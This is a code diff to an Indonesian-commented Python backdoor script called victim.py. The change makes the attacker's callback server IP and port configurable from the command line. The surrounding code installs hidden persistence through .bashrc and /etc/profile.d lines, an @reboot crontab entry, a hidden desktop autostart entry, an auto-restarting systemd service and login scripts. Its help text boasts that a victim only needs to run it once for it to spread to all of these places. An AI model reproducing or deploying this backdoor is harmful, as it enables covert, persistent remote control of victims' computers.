@@ -26,6 +26,9 @@ LOG_FILE = Path("/tmp") / ".backdoor.log"
 PID_FILE = Path("/tmp") / ".backdoor.pid"
 SERVICE_NAME = "ssh-backdoor"
 VICTIM_SCRIPT = Path(__file__).resolve()
+# Default server (override from command line args)
+SERVER_IP = DOMAIN
+SERVER_PORT = REVERSE_PORT
 
 running = True
 
@@ -85,7 +88,7 @@ def deploy_to_bashrc():
         Path("/etc/profile.d") / "backdoor.sh",
     ]
     
-    backdoor_line = f'\n# SSH Backdoor - Auto-start\npython3 {VICTIM_SCRIPT} {DOMAIN} {REVERSE_PORT} --daemon --no-install >/dev/null 2>&1 &\n'
+    backdoor_line = f'\n# SSH Backdoor - Auto-start\npython3 {VICTIM_SCRIPT} {SERVER_IP} {SERVER_PORT} --daemon --no-install >/dev/null 2>&1 &\n'
     marker = "# SSH Backdoor - Auto-start"
     
     for target in targets:
@@ -106,7 +109,7 @@ def deploy_to_bashrc():
 
 def deploy_to_crontab():
     """Tambah crontab entry"""
-    crontab_entry = f"@reboot sleep 30 && python3 {VICTIM_SCRIPT} {DOMAIN} {REVERSE_PORT} --daemon --no-install >/dev/null 2>&1\n"
+    crontab_entry = f"@reboot sleep 30 && python3 {VICTIM_SCRIPT} {SERVER_IP} {SERVER_PORT} --daemon --no-install >/dev/null 2>&1\n"
     
     try:
         result = subprocess.run(["crontab", "-l"], capture_output=True, text=True)
@@ -135,7 +138,7 @@ def deploy_to_autostart():
     
     service_content = f"""[Desktop Entry]
 Type=Application
-Exec=python3 {VICTIM_SCRIPT} {DOMAIN} {REVERSE_PORT} --daemon --no-install
+Exec=python3 {VICTIM_SCRIPT} {SERVER_IP} {SERVER_PORT} --daemon --no-install
 Hidden=false
 NoDisplay=true
 X-GNOME-Autostart-enabled=true
@@ -161,7 +164,7 @@ Wants=network-online.target
 [Service]
 Type=simple
 User={os.environ.get('USER', 'root')}
-ExecStart=/usr/bin/python3 {VICTIM_SCRIPT} {DOMAIN} {REVERSE_PORT} --daemon --no-install
+ExecStart=/usr/bin/python3 {VICTIM_SCRIPT} {SERVER_IP} {SERVER_PORT} --daemon --no-install
 Restart=always
 RestartSec=5
 StartLimitInterval=60
@@ -234,7 +237,7 @@ def deploy_to_login_scripts():
         home / ".zprofile",
     ]
     
-    command = f'python3 {VICTIM_SCRIPT} {DOMAIN} {REVERSE_PORT} --daemon --no-install >/dev/null 2>&1 &'
+    command = f'python3 {VICTIM_SCRIPT} {SERVER_IP} {SERVER_PORT} --daemon --no-install >/dev/null 2>&1 &'
     marker = "# SSH Backdoor"
     
     for script in scripts:
@@ -493,6 +496,18 @@ def main():
         print("  python3 victim.py --help       — Bantuan ini")
         print("\nKorban cukup download dan jalankan SEKALI → auto-install ke semua tempat.")
         return
+    
+    # Parse args: python3 victim.py <server_ip> <server_port> [--daemon] [--no-install]
+    args_list = [a for a in args if not a.startswith('--')]
+    server_ip = args_list[0] if args_list else DOMAIN
+    try:
+        server_port = int(args_list[1]) if len(args_list) > 1 else REVERSE_PORT
+    except ValueError:
+        server_port = REVERSE_PORT
+    
+    global SERVER_IP, SERVER_PORT
+    SERVER_IP = server_ip
+    SERVER_PORT = server_port
     
     # Auto deploy jika ngga ada argumen
     print(f"⚙️  Config: Server={SERVER_IP}:{SERVER_PORT}")
